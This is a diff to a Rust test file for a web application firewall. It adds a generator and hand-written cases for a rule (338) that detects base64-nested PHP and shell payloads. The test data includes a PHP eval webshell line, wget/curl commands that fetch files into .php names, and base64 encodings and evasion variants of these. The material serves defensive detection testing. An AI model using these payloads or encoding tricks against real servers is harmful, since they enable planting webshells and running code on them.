@@ -1,5 +1,5 @@
 //! The rules on a request's fields and on a request as a whole (`src/batch.rs`,
-//! `src/magento.rs`, `src/objects.rs`, `src/origin.rs`, `src/plugins.rs`, `src/posted.rs`,
+//! `src/magento.rs`, `src/nested.rs`, `src/objects.rs`, `src/origin.rs`, `src/plugins.rs`, `src/posted.rs`,
 //! `src/upload.rs`): by hand, and with
 //! `CFM_WAF_LUA` (`make test-rust`) against CFM's own `check()` with these rules alone, on
 //! made-up requests, and `fixtures/requests.tsv` (its answers, recorded;
@@ -23,9 +23,9 @@ impl Gen {
 macro_rules! rules {
     ($($id:literal)*) => { [$(($id, include_str!(concat!("fixtures/rule-", $id, ".json")))),*] };
 }
-const RULES: [(u32, &str); 45] = rules!(329 333 440 503 530 10001 10002 10003 10004 10005 10006 10007 10008 10009 10010 10011
+const RULES: [(u32, &str); 46] = rules!(329 333 440 503 530 10001 10002 10003 10004 10005 10006 10007 10008 10009 10010 10011
     10013 10014 10016 10017 10018 10019 10020 10021 10022 10024 10025 10026 10027 10028 10029 10030 10031 10033 10034 10035
-    10036 10037 10038 10039 10040 10041 10042 10043 10044);
+    10036 10037 10038 10039 10040 10041 10042 10043 10044 338);
 
 fn load(rules: &[&str]) -> RuleSet {
     let s = RuleSet::load(format!(r#"{{"version": 1, "rules": [{}]}}"#, rules.join(",")).as_bytes());
@@ -1232,6 +1232,51 @@ fn dropper(g: &Gen) -> Req {
     r
 }
 
+/// Base64 of a text with base64 of PHP in it, or with a command that writes a file.
+fn nested(g: &Gen) -> Req {
+    let code = mostly(g, &["<?php eval($_POST[1]);", "<?php\n", "<?php echo 1;"], &["<?PHP echo 1;", "a<?php x", "<?= 1 ?>"]);
+    let inner = String::from_utf8(base64(code.as_bytes())).unwrap();
+    let text = match g.next(8) {
+        0..=3 => {
+            let open = pick(g, &["", "\"", "x", "'", " ", "=", "/", "-", "\\n", ","]);
+            format!("{{\"a\":[1,{open}{inner}\"]}}")
+        }
+        4 | 5 => {
+            let c = mostly(g, &["wget http://a.gr/x -O a.php", "curl -o b.PHTML http://a", "echo 1 > x.php", "touch -r a b.php", "echo x | tee c.php"], &["wget http://a.gr/x", "echo 1 > x.txt", "touch a", "ls -la"]);
+            let esc = c.replace('/', pick(g, &["/", "\\/", "\\u002f"]));
+            format!("{}{esc}{}", pick(g, &["", "{\"c\":\"", "a;", "x "]), pick(g, &["", "\"}", ";"]))
+        }
+        6 => inner,
+        _ => "a text of its own, with nothing in it".into(),
+    };
+    // 30 bytes make the 40 it reads
+    let mut text = [&b"  "[g.next(3)..], text.as_bytes()].concat();
+    text.resize(text.len().max(26 + g.next(12)), b' ');
+    let mut v = base64(&text);
+    match g.next(8) {
+        0 => v.retain(|&c| c != b'='),
+        1 => v.iter_mut().for_each(|c| *c = match *c { b'+' => b'-', b'/' => b'_', c => c }),
+        2 => v = v.chunks(20).collect::<Vec<_>>().join(pick(g, &["\r\n", "\n", "\t", "\\n", "\\r\\n", " "]).as_bytes()),
+        3 => v.iter_mut().filter(|c| **c == b'+').for_each(|c| *c = b' '),
+        4 => v.truncate(v.len() - g.next(5)),
+        5 => v.extend(pick(g, &["=", "==", "=a", " ", "\n", "!", "\r\n=="]).bytes()),
+        _ => {}
+    }
+    let mut r = req(g, &["POST", "POST", "POST", "GET"], pick(g, &["/", "/index.php"]));
+    if g.next(2) == 0 {
+        fill(g, &mut r, vec![(pick(g, &["a", "data", "x[y]"]).into(), v)]);
+        return r;
+    }
+    let slashes = g.next(3) == 0;
+    let v: Vec<u8> = v.into_iter().flat_map(|c| if slashes && c == b'/' { b"\\/".to_vec() } else { vec![c] }).collect();
+    let (open, close) = [("{\"a\":\"", "\"}"), ("[1, \"x\",\"", "\"]"), (" {\"a\":\"{\\\"b\\\":\\\"", "\\\"}\"}"), ("{\"a\":\"", ""), ("\"", "\""), ("{\"a\":\"", " \"}"), ("{\"a\\n\":\"\\\\n\",\"b\":\"", "\"}")][g.next(7)];
+    r.body = [open.as_bytes(), &v, close.as_bytes()].concat();
+    let ct = pick(g, &["application/json", "application/json", "text/plain", "Application/X-JSON; a", FORM, ""]);
+    r.headers.push((NAMES[0], ct.into()));
+    cut(g, &mut r, 12);
+    r
+}
+
 fn made(g: &Gen, id: u32) -> Req {
     match id {
         329 | 333 => {
@@ -1247,6 +1292,7 @@ fn made(g: &Gen, id: u32) -> Req {
             login(g, &mut r, if id == 333 { 1 } else { 6 });
             r
         }
+        338 => nested(g),
         440 => dropper(g),
         503 => admin(g),
         530 => cart(g),
@@ -1326,6 +1372,8 @@ fn near(g: &Gen, id: u32) -> Req {
     r
 }
 
+const TWICE: &str = "eyJhIjoiUEQ5d2FIQWdaWFpoYkNna1gxQlBVMVJiTVYwcE93PT0ifQ==";
+
 #[test]
 fn by_hand() {
     let s = load(&RULES.map(|r| r.1));
@@ -1346,6 +1394,11 @@ fn by_hand() {
         (post("/", "mail[%23post_render][]=x", ""), "10030=POST_RENDER"),
         (post("/forum/ajax/render/x", "", "pagenum=1^2"), "10043=PAGE_FIELD"),
         (post("/", "", "a=1"), ""),
+        // {"a":"PD9waHAgZXZhbCgkX1BPU1RbMV0pOw=="}, as a field, in the query and in JSON
+        (post("/", "", &format!("a={TWICE}")), "338=NESTED_PHP_OPENER"),
+        (post("/", &format!("a={TWICE}"), ""), "338=NESTED_PHP_OPENER"),
+        (Req { headers: vec![("Content-Type", b"application/json".to_vec())], ..post("/", "", &format!("{{\"a\":\"{TWICE}\"}}")) }, "338=NESTED_PHP_OPENER"),
+        (post("/", "", "a=d2dldCAtTyBhLnBocCBodHRwOi8vYS5nci94LnR4dA=="), "338=NESTED_SHELL_FETCH_TO_EXEC"),
         // JSON that is no list and no object
         (post("/", "", "action=rocket_beacon&results=%22preconnect%22"), "10035=UNPARSED!22707265636f6e6e65637422"),
         // the quote that closes a key opens the next
@@ -1492,6 +1545,7 @@ const WORDS: &[&str] = &[
     "<a b=", "<", "< ", "<a:b c:type=\"", ":type=\"map", "<!doctype ", "<!doctype a public\"\"", "<!DOCTYPE a ", "<!", "&#", "&#x3c;!", "&lt;", "&amp;", "\\u0000", "\\u003c", "\\\"", "\\n", "\"custom_options\":", "\"\\u0063\":", "\"\"", "\"",
     "[file_info", "&a[file_info][x]=1", "&services=quoteCart", "--x\n", "--x\na: b\n\n", "--x\nContent-Disposition: a\n", "--x\nContent-Disposition: a; filename=\"a.php\"\n\n", "--x\nContent-Disposition: a; name=\"a[\"; filename=sess_\n\nO:1",
     "PK\u{3}\u{4}", "PK\u{1}\u{2}", "a.ph", "o:", "o%3a1", "\0\u{8}", "\u{1}\u{1}\0\u{1}\0\u{8}\0\0\0\u{1}", "\u{b}\u{1}REMOTE_ADDR", "name='image_jpg'", "$_get<?", "filename=a.php\r\n", "/v1/carts/", "/rest/", "/soap", "/",
+    "a=UEQ5d2FIQWdaWFpoYkNna1gxQlBVMVJiTVYwcE93PT0gUEQ5d2FI&", "O3dnZXQgLU8gYS5waHAg", "\"O3dnZXQgLU8gYS5waCAgO3dnZXQgLU8gYS5waCAgO3RvdWNoIC1kIGEg\"", "O2VjaG8gPiBh", "\"QUFBQUFB", "QUFB",
 ];
 
 /// Every rule CFM has on a request.
@@ -1500,7 +1554,7 @@ fn all_rules() -> RuleSet {
     let files = std::fs::read_dir(&dir).unwrap().map(|f| f.unwrap().path()).filter(|f| f.extension().is_some_and(|e| e == "json"));
     let files: Vec<String> = files.map(|f| std::fs::read_to_string(f).unwrap()).filter(|r| r.contains(r#""phase": "request""#)).collect();
     let s = load(&files.iter().map(|r| &r[..]).collect::<Vec<_>>());
-    assert!(s.request.len() >= 106, "{}", s.summary());
+    assert!(s.request.len() >= 108, "{}", s.summary());
     s
 }
 
